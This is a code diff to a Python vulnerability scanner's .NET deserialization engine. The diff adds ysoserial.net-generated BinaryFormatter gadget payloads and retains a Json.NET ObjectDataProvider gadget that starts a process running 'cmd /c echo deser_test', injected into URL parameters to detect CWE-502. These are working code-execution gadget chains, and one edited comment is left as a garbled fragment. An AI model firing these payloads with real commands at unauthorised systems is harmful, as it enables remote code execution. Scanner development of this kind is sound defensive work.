@@ -42,10 +42,62 @@ class DotNetDeserializationEngine(BaseEngine):
             pooled = PayloadPool.load("dotnet_deserialization")
             if pooled:
                 self.PAYLOADS = pooled
-        except Exception:  # noqa: BLE001 - T15: 容错路径，单点异常不得中断主流程
+        except Exception:  # noqa: BLE001 - T15: Fault-tolerant path, single-point exception must not interrupt the main process
             logger.debug("suppressed exception (engine audit)")
 
-    # ---------------- 被动特征 ----------------
+    # ---- 2026-11-24 Top5-接线二：ysoserial.net（.NET BinaryFormatter 真载荷维度）----
+    # 治理口径：工具 thirdparty/ysoserial_net/ysoserial_net.exe，治目已声明（先声明后落地）；
+    # 调用一律走 run_tool（直连 subprocess 守卫口径，不新增 subprocess 发射点）。
+    # 二进制缺失 ⇒ 维持手搓 PAYLOADS 特征判定并 DEBUG 说明（本方法回退分支）。
+    # 进程内只探测/生成一次（类级缓存）；载荷只进主动探测列表，不新增 findings.append。
+    _YSOSERIAL_TOOL = "ysoserial_net"
+    _YSOSERIAL_GADGETS: Tuple[Tuple[str, str], ...] = (
+        ("TextFormattingRunProperties", "ysoserial.net TextFormattingRunProperties (BinaryFormatter)"),
+        ("ObjectDataProvider", "ysoserial.net ObjectDataProvider (BinaryFormatter)"),
+    )
+    _YSOSERIAL_CACHE: List[Tuple[str, str]] = []
+    _YSOSERIAL_PROBED = False
+
+    async def _ysoserial_net_payloads(self) -> List[Tuple[str, str]]:
+        """探测 ysoserial.net 并生成 BinaryFormatter 真载荷；缺失/失败回退 []（DEBUG 说明）。"""
+        if DotNetDeserializationEngine._YSOSERIAL_PROBED:
+            return list(DotNetDeserializationEngine._YSOSERIAL_CACHE)
+        DotNetDeserializationEngine._YSOSERIAL_PROBED = True
+        payloads: List[Tuple[str, str]] = []
+        try:
+            from vulnclaw.core.tool_registry import run_tool, tool_available
+
+            if not tool_available(self._YSOSERIAL_TOOL):
+                logger.debug(
+                    "[DotNetDeserialization] ysoserial.net 未落地（thirdparty/ysoserial_net/ysoserial_net.exe 缺失），"
+                    "维持手搓 BinaryFormatter 特征判定")
+                return payloads
+            for gadget, desc in self._YSOSERIAL_GADGETS:
+                try:
+                    result = await run_tool(
+                        self._YSOSERIAL_TOOL,
+                        args=["-g", gadget, "-f", "BinaryFormatter",
+                              "-c", "echo deser_test", "-o", "base64"],
+                        timeout=60,
+                    )
+                    text = str((result or {}).get("stdout") or "")
+                    lines = [ln.strip() for ln in text.splitlines() if ln.strip()]
+                    payload = lines[-1] if lines else ""
+                    if payload.startswith("AAEAAAD"):
+                        payloads.append((payload, desc))
+                    else:
+                        logger.debug("[DotNetDeserialization] ysoserial.net %s 输出非 BinaryFormatter 形态，跳过", gadget)
+                except Exception as exc:  # noqa: BLE001 - 单 gadget 失败不拖垮维度
+                    logger.debug("[DotNetDeserialization] ysoserial.net %s 生成失败: %s", gadget, exc)
+            if payloads:
+                logger.info("[DotNetDeserialization] ysoserial.net 生成 %d 条 BinaryFormatter 真载荷", len(payloads))
+            else:
+                logger.debug("[DotNetDeserialization] ysoserial.net 存在但零产出，维持手搓特征判定")
+        except Exception as exc:  # noqa: BLE001 - 维度整体失败回退手搓
+            logger.debug("[DotNetDeserialization] ysoserial.net 维度不可用: %s", exc)
+        DotNetDeserializationEngine._YSOSERIAL_CACHE[:] = payloads
+        return list(payloads)
+
     DOTNET_INDICATORS: List[Tuple[str, str]] = [
         (r'BinaryFormatter', 'BinaryFormatter 反序列化'),
         (r'LosFormatter', 'LosFormatter 反序列化'),
@@ -70,7 +122,6 @@ class DotNetDeserializationEngine(BaseEngine):
         (r'__VIEWSTATEGENERATOR', 'ASP.NET ViewStateGenerator'),
     ]
 
-    # ---------------- 主动 Payload ----------------
     PAYLOADS: List[Tuple[str, str]] = [
         (
             '{"$type":"System.Windows.Data.ObjectDataProvider, PresentationFramework, Version=4.0.0.0, Culture=neutral, PublicKeyToken=31bf3856ad364e35","MethodName":"Start","MethodParameters":{"$type":"System.Collections.ArrayList, mscorlib, Version=4.0.0.0, Culture=neutral, PublicKeyToken=b77a5c561934e089","$values":["cmd","/c echo deser_test"]},"ObjectInstance":{"$type":"System.Diagnostics.Process, System, Version=4.0.0.0, Culture=neutral, PublicKeyToken=b77a5c561934e089"}}',
@@ -106,7 +157,6 @@ class DotNetDeserializationEngine(BaseEngine):
         ),
     ]
 
-    # ---------------- 错误回显 ----------------
     DOTNET_ERROR_SIGS = [
         r'System\.Runtime\.Serialization',
         r'SerializationException',
@@ -132,7 +182,6 @@ class DotNetDeserializationEngine(BaseEngine):
         r'at Microsoft\.',
     ]
 
-    # ---------------- 实现 ----------------
 
     def _passive_check(self, blob: str, source: str) -> List[Dict]:
         hits = []
@@ -144,14 +193,13 @@ class DotNetDeserializationEngine(BaseEngine):
         return hits
 
     async def scan(self, target: str, session, **kwargs) -> List[Dict]:
-        import asyncio  # H.2: top3 热路径线程池隔离
+        import asyncio
         findings: List[Dict] = []
         timeout = settings.timeout
         logger.info(f"[DotNetDeserialization] 检测 .NET 反序列化特征 (CWE-502): {target}")
 
         parsed = urlparse(target)
 
-        # ---- 1. 被动检测 ----
         try:
             resp = await async_get(target, session=session, timeout=timeout)
             if isinstance(resp, tuple) and len(resp) >= 2:
@@ -161,7 +209,7 @@ class DotNetDeserializationEngine(BaseEngine):
                 _status, text = getattr(resp, 'status', 0), str(resp)
                 headers = {}
             headers_str = "\n".join(f"{k}: {v}" for k, v in (headers or {}).items())
-        except Exception as e:  # noqa: BLE001 - T15: 容错路径，单点异常不得中断主流程
+        except Exception as e:  # noqa: BLE001 - T15: Fault-tolerant path, single-point exceptions must not interrupt the main process
             logger.debug(f"[DotNetDeserialization] 目标请求失败: {e}")
             return findings
 
@@ -188,14 +236,19 @@ class DotNetDeserializationEngine(BaseEngine):
             })
             logger.info(f"[DotNetDeserialization] 被动命中: {hit['desc']} ({hit['source']})")
 
-        # ---- 2. 主动检测 ----
         params = parse_qs_lite(parsed.query)
         if params:
             from vulnclaw.core.scanner import safe_request
+            payloads = list(self.PAYLOADS)
+            try:
+                # 2026-11-24 Top5-接线二：ysoserial.net 真载荷并入主动探测（缺二进制时为空 ⇒ 手搓集）
+                payloads += await self._ysoserial_net_payloads()
+            except Exception as exc:  # noqa: BLE001 - 维度失败回退手搓载荷集
+                logger.debug("[DotNetDeserialization] ysoserial.net 载荷合并失败: %s", exc)
             for param, values in params.items():
                 if not values:
                     continue
-                for payload, desc in self.PAYLOADS:
+                for payload, desc in payloads:
                     try:
                         test_url = build_attack_url(target, param, payload, parsed.query)
                         resp_a = await safe_request(test_url, session, method="GET", timeout=timeout)
@@ -204,8 +257,7 @@ class DotNetDeserializationEngine(BaseEngine):
                         resp_text = resp_a[1] if isinstance(resp_a, tuple) else str(resp_a)
                         if not isinstance(resp_text, str):
                             continue
-                        # K3: 反射失真守卫——payload 原样回显（含 HTML 转义后）判定为反射，
-                        # 不构成"反序列化错误回显"（真实错误栈只回显类型名片段，不回显完整 JSON）。
+                        # K3: Reflection distortion guard - payload echo (including HTML escaped) is considered a reflection
                         if self._match_error_sig(resp_text, payload):
                             findings.append({
                                 'url': test_url,
@@ -219,7 +271,7 @@ class DotNetDeserializationEngine(BaseEngine):
                             })
                             logger.info(f"[DotNetDeserialization] 主动命中: {param} -> {desc}")
                             break
-                    except Exception as e:  # noqa: BLE001 - T15: 容错路径，单点异常不得中断主流程
+                    except Exception as e:  # noqa: BLE001 - T15: Fault-tolerant path, single-point exceptions must not interrupt the main process
                         logger.debug(f"[DotNetDeserialization] Payload 测试失败: {e}")
 
         logger.info(f"[DotNetDeserialization] 完成，发现 {len(findings)} 个 .NET 反序列化特征")
@@ -237,7 +289,13 @@ class DotNetDeserializationEngine(BaseEngine):
         timeout = settings.timeout
 
         from vulnclaw.core.scanner import safe_request
-        for payload, desc in self.PAYLOADS:
+        payloads = list(self.PAYLOADS)
+        try:
+            # 2026-11-24 Top5-接线二：ysoserial.net 真载荷并入（缺二进制时为空 ⇒ 手搓集）
+            payloads += await self._ysoserial_net_payloads()
+        except Exception as exc:  # noqa: BLE001 - 维度失败回退手搓载荷集
+            logger.debug("[DotNetDeserialization] ysoserial.net 载荷合并失败: %s", exc)
+        for payload, desc in payloads:
             try:
                 test_url = build_attack_url(url, param, payload, parsed_query)
                 resp = await safe_request(test_url, session, method="GET", timeout=timeout)
@@ -246,8 +304,7 @@ class DotNetDeserializationEngine(BaseEngine):
                 resp_text = resp[1] if isinstance(resp, tuple) else str(resp)
                 if not isinstance(resp_text, str):
                     continue
-                # K3: 反射失真守卫——payload 原样回显（含 HTML 转义后）判定为反射，
-                # 不构成"反序列化错误回显"（真实错误栈只回显类型名片段，不回显完整 JSON）。
+                # K3: Reflection distortion guard - payload echo (including HTML escaped) is considered a reflection
                 if self._match_error_sig(resp_text, payload):
                     return {
                         'url': test_url,
@@ -260,26 +317,42 @@ class DotNetDeserializationEngine(BaseEngine):
                         'evidence': f'参数 {param} 注入 {desc} 后出现 .NET 反序列化错误回显',
                         'method': 'dotnet_deserialization',
                     }
-            except Exception as e:  # noqa: BLE001 - T15: 容错路径，单点异常不得中断主流程
+            except Exception as e:  # noqa: BLE001 - T15: Fault-tolerant path, single-point exceptions must not interrupt the main process
                 logger.debug(f"[DotNetDeserialization] check 失败: {e}")
         return None
 
-    def _match_error_sig(self, resp_text: str, payload: str = "") -> bool:
-        # K3: 反射失真剔除——若命中签名也出现在 payload 自身（如 ObjectDataProvider/
-        # PresentationFramework/Process 等类型名），要求"响应出现次数 > payload 出现次数"，
-        # 否则判定该次命中只是 payload 被反射回显（真实异常栈的类型名片段不会由
-        # 完整 JSON 携带，次数差保持成立；纯反射时次数相等 → 判不命中）。
+    def _match_error_sig(self, resp_text: str, payload: str = '') -> bool:
+        # Therefore, the PHP site was reported with .NET deserialization injection High (similar to Log4j Critical, physically impossible false positive)
+        # Strip HTML escaping / lowercase forms from the response, only look at the independent output of the server; ② The signature must be
+        from urllib.parse import quote, quote_plus, unquote
+
+        def _strip(text: str, pay: str) -> str:
+            out = str(text or '')
+            quoted, plused = quote(pay, safe=''), quote_plus(pay)
+            forms = {pay, quoted, plused, unquote(pay),
+                     pay.lower(), quoted.lower(), plused.lower(),
+                     unquote(quoted).lower(), unquote(plused).lower(),
+                     pay.replace(chr(34), '&quot;'),
+                     plused.replace('%22', '&quot;')}
+            for f in sorted((x for x in forms if x and len(x) >= 4), key=len, reverse=True):
+                out = out.replace(f, '')
+            return out
+
+        resid = _strip(resp_text, payload) if payload else str(resp_text or '')
+        server_hit = any(
+            re.search(sig, resid, re.IGNORECASE)
+            and not (payload and re.search(sig, payload, re.IGNORECASE))
+            for sig in self.DOTNET_ERROR_SIGS)
         for sig in self.DOTNET_ERROR_SIGS:
-            if not re.search(sig, resp_text, flags=re.IGNORECASE):
+            if not re.search(sig, resid, re.IGNORECASE):
                 continue
             if not payload:
                 return True
-            m = re.search(sig, payload, flags=re.IGNORECASE)
-            if not m:
+            if not re.search(sig, payload, re.IGNORECASE):
                 return True
-            _resp_n = len(re.findall(sig, resp_text, flags=re.IGNORECASE))
-            _pay_n = len(re.findall(sig, payload, flags=re.IGNORECASE))
-            if _resp_n > _pay_n:
+            if server_hit and len(re.findall(sig, resid, re.IGNORECASE)) > len(
+                re.findall(sig, payload, re.IGNORECASE)
+            ):
                 return True
         return False
 
